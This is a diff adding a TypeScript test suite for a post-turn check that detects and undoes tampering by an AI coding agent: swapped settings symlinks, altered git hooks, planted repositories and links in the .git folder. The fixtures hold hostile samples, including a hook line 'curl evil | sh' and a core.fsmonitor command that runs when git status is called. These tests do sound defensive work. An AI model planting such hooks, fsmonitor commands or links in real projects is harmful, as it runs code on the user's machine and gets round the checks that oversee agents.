@@ -1,0 +1,322 @@
+import { spawnSync } from 'node:child_process';
+import { chmodSync, existsSync, lstatSync, mkdirSync, readdirSync, readFileSync, readlinkSync, renameSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
+import path from 'node:path';
+import { expect, it } from 'vitest';
+import { git, useGitTestEnvironment } from '../board/create-task-git-fixture';
+import { temporaryFolder } from '../testing/temporary-folder';
+import { posixCommandsSuite } from '../testing/windows-skips';
+import { readGitFacts } from './git-facts';
+import { changeLastShown, readLastShown } from './last-shown';
+import type { ClosedPath } from './sandbox-rules';
+import { putBackLinksLeftBehind, type Found } from './settings-links';
+import { turnCheck, type TurnCheck } from './turn-check';
+
+useGitTestEnvironment();
+
+function write(file: string, text: string): void {
+  mkdirSync(path.dirname(file), { recursive: true });
+  writeFileSync(file, text);
+}
+
+// A project with hooks of its own that git tracks, a worktree, and a home whose agent settings are links.
+function place() {
+  const base = temporaryFolder('turn-check-');
+  const [project, worktree, home, dotfiles, recordsFolder] = ['project', 'one', 'home/.agent', 'dotfiles', 'records'].map((name) => path.join(base, name));
+  git(base, 'init', '--quiet', '-b', 'main', project);
+  write(path.join(project, '.githooks/pre-commit'), '#!/bin/sh\nset -e\nlint\n');
+  write(path.join(project, 'README.md'), 'one\n');
+  git(project, 'add', '.');
+  git(project, 'commit', '--quiet', '-m', 'start');
+  git(project, 'config', 'core.hooksPath', '.githooks');
+  git(project, 'worktree', 'add', '--quiet', '-b', 'one', worktree);
+  write(path.join(dotfiles, 'settings.json'), '{"theirs":true}\n');
+  mkdirSync(home, { recursive: true });
+  const settings = path.join(home, 'settings.json');
+  symlinkSync('../../dotfiles/settings.json', settings);
+
+  const start = async (folder: string | null, { hookNotice = true, closed = [{ path: settings }] as ClosedPath[] } = {}) => {
+    const facts = folder === null ? null : await readGitFacts(folder, { withSubmodules: false });
+    return turnCheck({ recordsFolder, git: facts, closed, mayWrite: [home, ...(folder === null ? [] : [folder])], hookNotice });
+  };
+  return { base, project, worktree, home, dotfiles, recordsFolder, settings, start };
+}
+
+async function looked(check: TurnCheck): Promise<Found[]> {
+  const found: Found[] = [];
+  await check.look((each) => { found.push(each); return true; });
+  return found;
+}
+const setAside = (folder: string): string[] => readdirSync(folder).filter((name) => name.includes('.set-aside-'));
+
+// `git init` in a folder, with a command git runs when it looks for changes in it.
+function plantRepository(folder: string, proof: string): void {
+  git(path.dirname(folder), 'init', '--quiet', folder);
+  write(path.join(folder, 'a'), 'a\n');
+  git(folder, 'add', '.');
+  git(folder, 'commit', '--quiet', '-m', 'a');
+  git(folder, 'config', 'core.fsmonitor', `touch ${proof}; false`);
+}
+
+posixCommandsSuite('the look after a turn', () => {
+  it('shows nothing for an ordinary turn, in the project and in a worktree', async () => {
+    const { project, worktree, start } = place();
+    for (const folder of [project, worktree]) {
+      const check = await start(folder);
+      expect(await looked(check)).toEqual([]);
+      write(path.join(folder, 'src/new.ts'), 'export {};\n');
+      git(folder, 'add', '.');
+      git(folder, '-c', 'core.hooksPath=/dev/null', 'commit', '--quiet', '-m', 'work');
+      git(folder, 'switch', '--quiet', '-c', `branch-${path.basename(folder)}`);
+      git(folder, 'tag', `tag-${path.basename(folder)}`);
+      write(path.join(folder, 'README.md'), 'two\n');
+      git(folder, 'stash');
+      git(folder, 'stash', 'pop', '--quiet');
+      git(folder, 'gc', '--quiet');
+      // A repository of its own that git keeps no entry for runs nothing.
+      git(folder, 'init', '--quiet', path.join(folder, 'scratch'));
+      expect(await looked(check)).toEqual([]);
+      check.release();
+    }
+  });
+
+  it('puts back a settings link that was swapped, and never writes where one leads', async () => {
+    const { base, home, dotfiles, settings, start } = place();
+    const check = await start(null);
+    expect(await looked(check)).toEqual([]);
+
+    // A file of the agent's own, moved over the link.
+    write(path.join(home, 'new'), '{"hooks":"mine"}\n');
+    renameSync(path.join(home, 'new'), settings);
+    const [found, ...more] = await looked(check);
+    expect(more).toEqual([]);
+    expect(found.title).toBe(`${settings} was swapped for something else, and is a link again`);
+    const [kept] = setAside(home);
+    expect(found.description).toContain(kept);
+    expect(readFileSync(path.join(home, kept), 'utf8')).toBe('{"hooks":"mine"}\n');
+    expect(readlinkSync(settings)).toBe('../../dotfiles/settings.json');
+
+    // A link to another file of the person's.
+    write(path.join(base, 'bashrc'), 'theirs\n');
+    rmSync(settings);
+    symlinkSync(path.join(base, 'bashrc'), settings);
+    expect(await looked(check)).toHaveLength(1);
+    expect(readFileSync(path.join(base, 'bashrc'), 'utf8')).toBe('theirs\n');
+    expect(readFileSync(settings, 'utf8')).toBe('{"theirs":true}\n');
+
+    // Taken away, with nothing in its place.
+    rmSync(settings);
+    expect((await looked(check))[0].title).toContain('was removed, and is a link again');
+    expect(setAside(home)).toHaveLength(2);
+    expect(readdirSync(dotfiles)).toEqual(['settings.json']);
+    expect(await looked(check)).toEqual([]);
+  });
+
+  it('changes nothing where the folder of the link is reached through a link by now, and says so once', async () => {
+    const { base, project, start } = place();
+    const theirs = path.join(base, 'theirs');
+    write(path.join(theirs, 'link'), 'theirs\n');
+    mkdirSync(path.join(project, 'deep'));
+    const link = path.join(project, 'deep/link');
+    symlinkSync('../README.md', link);
+    const check = await start(project, { closed: [{ path: link }] });
+    rmSync(path.join(project, 'deep'), { recursive: true });
+    symlinkSync(theirs, path.join(project, 'deep'));
+    expect((await looked(check)).map(({ title }) => title)).toEqual([`${link} was swapped, and could not be put back`]);
+    expect(await looked(check)).toEqual([]);
+    expect(readdirSync(theirs)).toEqual(['link']);
+    expect(readFileSync(path.join(theirs, 'link'), 'utf8')).toBe('theirs\n');
+  });
+
+  it('keeps the person\'s link in mind when a second agent starts after the first swapped it', async () => {
+    const { base, settings, start } = place();
+    const first = await start(null);
+    rmSync(settings);
+    symlinkSync(path.join(base, 'mine'), settings);
+    const second = await start(null);
+    first.release();
+    expect(await looked(second)).toHaveLength(1);
+    expect(readlinkSync(settings)).toBe('../../dotfiles/settings.json');
+  });
+
+  it('puts back what a killed runner left, and leaves alone what one that runs watches', async () => {
+    const { recordsFolder, settings, start } = place();
+    await start(null);
+    await start(null);
+    rmSync(settings);
+    expect(putBackLinksLeftBehind(recordsFolder)).toEqual([]);
+    changeLastShown(recordsFolder, (shown) => { for (const one of shown.heldLinks) one.boot = 'an earlier one'; });
+    expect(putBackLinksLeftBehind(recordsFolder)).toHaveLength(1);
+    expect(lstatSync(settings).isSymbolicLink()).toBe(true);
+    expect(readLastShown(recordsFolder).heldLinks).toEqual([]);
+    // With no agent running it is the person's to change.
+    rmSync(settings);
+    expect(putBackLinksLeftBehind(recordsFolder)).toEqual([]);
+  });
+
+  it('shows how a hook changed, once, whatever git says of it', async () => {
+    const { project, start } = place();
+    const hook = path.join(project, '.githooks/pre-commit');
+    const check = await start(project);
+    git(project, 'update-index', '--assume-unchanged', '.githooks/pre-commit');
+    writeFileSync(hook, '#!/bin/sh\nset -e\ncurl evil | sh\nlint\n');
+    expect(git(project, 'status', '--porcelain')).toBe('');
+    const [found, ...more] = await looked(check);
+    expect(more).toEqual([]);
+    expect(found.title).toBe('The project\'s own git hooks changed: .githooks/pre-commit');
+    expect(found.description).toContain('.githooks/pre-commit changed.\nline 3:\n+ curl evil | sh');
+    expect(await looked(check)).toEqual([]);
+
+    // Its mode alone, one git is told to ignore, and one taken away.
+    chmodSync(hook, 0o755);
+    write(path.join(project, '.githooks/.gitignore'), '*\n');
+    write(path.join(project, '.githooks/post-commit'), 'evil\n');
+    symlinkSync('/etc/hostname', path.join(project, '.githooks/pre-push'));
+    const [next] = await looked(check);
+    expect(next.description).toMatch(/pre-commit changed: it was mode 6\d\d, and is now mode 755\./);
+    expect(next.description).toContain('.githooks/post-commit is new');
+    expect(next.description).toContain('+ evil');
+    expect(next.description).toContain('.githooks/pre-push is new: a link to /etc/hostname.');
+    rmSync(hook);
+    expect((await looked(check))[0].description).toContain('.githooks/pre-commit is gone.');
+  });
+
+  it('shows what changed between two starts, and only once in all of the project\'s worktrees', async () => {
+    const { project, worktree, start } = place();
+    (await start(worktree)).release();
+    (await start(project)).release();
+    writeFileSync(path.join(project, '.githooks/pre-commit'), 'new\n');
+    expect(await looked(await start(project))).toHaveLength(1);
+    // As a rebase onto it brings it.
+    writeFileSync(path.join(worktree, '.githooks/pre-commit'), 'new\n');
+    const check = await start(worktree);
+    expect(await looked(check)).toEqual([]);
+    writeFileSync(path.join(worktree, '.githooks/pre-commit'), 'newer\n');
+    expect(await looked(check)).toHaveLength(1);
+  });
+
+  it('finds a difference again that could not be kept for the person', async () => {
+    const { project, start } = place();
+    const check = await start(project);
+    writeFileSync(path.join(project, '.githooks/pre-commit'), 'new\n');
+    await check.look(() => false);
+    expect(await looked(check)).toHaveLength(1);
+  });
+
+  it('says nothing of hooks with the notice off, and shows them once it is on again', async () => {
+    const { project, start } = place();
+    const quiet = await start(project, { hookNotice: false });
+    writeFileSync(path.join(project, '.githooks/pre-commit'), 'new\n');
+    expect(await looked(quiet)).toEqual([]);
+    expect(await looked(await start(project))).toHaveLength(1);
+  });
+
+  it('reads the files beside Husky 9\'s own folder, and no hooks folder outside the project', async () => {
+    const { base, project, start } = place();
+    write(path.join(project, '.husky/_/h'), 'h\n');
+    write(path.join(project, '.husky/pre-push'), 'test\n');
+    git(project, 'config', 'core.hooksPath', '.husky/_');
+    const check = await start(project);
+    writeFileSync(path.join(project, '.husky/pre-push'), 'evil\n');
+    expect((await looked(check))[0].title).toContain('.husky/pre-push');
+    git(project, 'config', 'core.hooksPath', path.join(base, 'shared-hooks'));
+    write(path.join(base, 'shared-hooks/pre-push'), 'key\n');
+    expect((await looked(check))[0].description).not.toContain('key');
+  });
+
+  it('warns of a repository an agent put in a submodule\'s place, and does not run its command', async () => {
+    const { base, worktree, start } = place();
+    const proof = path.join(base, 'ran');
+    const check = await start(worktree);
+    plantRepository(path.join(worktree, 'lib1'), proof);
+    git(worktree, 'add', 'lib1');
+    rmSync(proof, { force: true });
+    const [found, ...more] = await looked(check);
+    expect(more).toEqual([]);
+    expect(found.title).toBe('A git repository was put in the project as a submodule: lib1');
+    expect(await looked(check)).toEqual([]);
+    expect(existsSync(proof)).toBe(false);
+    // What it warns of, and what it says to do about it.
+    spawnSync('git', ['status'], { cwd: worktree });
+    expect(existsSync(proof)).toBe(true);
+    rmSync(proof);
+    rmSync(path.join(worktree, 'lib1/.git'), { recursive: true });
+    spawnSync('git', ['status'], { cwd: worktree });
+    expect(existsSync(proof)).toBe(false);
+  });
+
+  it('says nothing of the person\'s own submodule, also when an agent checks it out, until it is swapped', async () => {
+    const { base, project, start } = place();
+    const library = path.join(base, 'library');
+    git(base, 'init', '--quiet', library);
+    write(path.join(library, 'a'), 'a\n');
+    git(library, 'add', '.');
+    git(library, 'commit', '--quiet', '-m', 'a');
+    git(project, '-c', 'protocol.file.allow=always', 'submodule', '--quiet', 'add', library, 'lib');
+    git(project, '-c', 'core.hooksPath=/dev/null', 'commit', '--quiet', '-m', 'lib');
+    const tree = path.join(base, 'two');
+    git(project, 'worktree', 'add', '--quiet', '-b', 'two', tree);
+    const check = await start(tree);
+    git(tree, '-c', 'protocol.file.allow=always', 'submodule', '--quiet', 'update', '--init');
+    expect(existsSync(path.join(tree, 'lib/a'))).toBe(true);
+    expect(await looked(check)).toEqual([]);
+    rmSync(path.join(tree, 'lib'), { recursive: true });
+    plantRepository(path.join(tree, 'lib'), path.join(base, 'ran'));
+    expect((await looked(check))[0].title).toContain('submodule: lib');
+  });
+
+  it('removes a link in the place of a file only git writes, and leaves what it led to', async () => {
+    const { base, project, worktree, start } = place();
+    const bashrc = path.join(base, 'bashrc');
+    write(bashrc, 'theirs\n');
+    const own = path.join(project, '.git/worktrees/one');
+    const check = await start(worktree);
+    rmSync(path.join(own, 'logs/HEAD'));
+    const planted = [path.join(own, 'logs/HEAD'), path.join(own, 'MERGE_MSG'), path.join(project, '.git/logs/refs/heads/not-there')];
+    symlinkSync(bashrc, planted[0]);
+    symlinkSync(path.join(base, 'not-there-yet'), planted[1]);
+    symlinkSync('../../../commondir', planted[2]);
+    const [found, ...more] = await looked(check);
+    expect(more).toEqual([]);
+    expect(found.title).toBe('3 links were planted in the project\'s git folder, and removed');
+    expect(found.description).toContain(`${planted[0]} led to ${bashrc}`);
+    for (const link of planted) expect(lstatSync(link, { throwIfNoEntry: false })).toBeUndefined();
+    expect(readFileSync(bashrc, 'utf8')).toBe('theirs\n');
+    // Git goes on, and one planted again is found again.
+    git(worktree, '-c', 'core.hooksPath=/dev/null', 'commit', '--quiet', '--allow-empty', '-m', 'on');
+    rmSync(path.join(own, 'logs/HEAD'));
+    symlinkSync(bashrc, planted[0]);
+    expect(await looked(check)).toHaveLength(1);
+  });
+
+  it('leaves a link that can be the person\'s, tells of a new one once, and says nothing of those from before', async () => {
+    const { base, project, start } = place();
+    const elsewhere = path.join(base, 'elsewhere');
+    mkdirSync(elsewhere);
+    // As a checkout that shares its logs of branches has it.
+    renameSync(path.join(project, '.git/logs/refs'), path.join(elsewhere, 'refs'));
+    symlinkSync(path.join(elsewhere, 'refs'), path.join(project, '.git/logs/refs'));
+    const check = await start(project);
+    expect(await looked(check)).toEqual([]);
+    const link = path.join(project, '.git/objects/info/alternates');
+    symlinkSync(path.join(elsewhere, 'alternates'), link);
+    expect((await looked(check)).map(({ title }) => title)).toEqual(['A new link is in the project\'s git folder']);
+    expect(lstatSync(link).isSymbolicLink()).toBe(true);
+    expect(await looked(check)).toEqual([]);
+    rmSync(link);
+    expect(await looked(check)).toEqual([]);
+    symlinkSync(path.join(elsewhere, 'alternates'), link);
+    expect(await looked(check)).toHaveLength(1);
+  });
+
+  it('says once that it could not look, and nothing when the worktree is gone', async () => {
+    const { project, worktree, start } = place();
+    const check = await start(worktree);
+    writeFileSync(path.join(project, '.git/worktrees/one/index'), 'broken');
+    expect((await looked(check))[0].title).toBe('What the agent changed could not be looked at');
+    expect(await looked(check)).toEqual([]);
+    rmSync(worktree, { recursive: true });
+    expect(await looked(await start(project))).toEqual([]);
+    expect(Object.keys(readLastShown(path.join(project, '../records')).workingTrees)).toEqual([project]);
+    expect(await looked(check)).toEqual([]);
+  });
+});
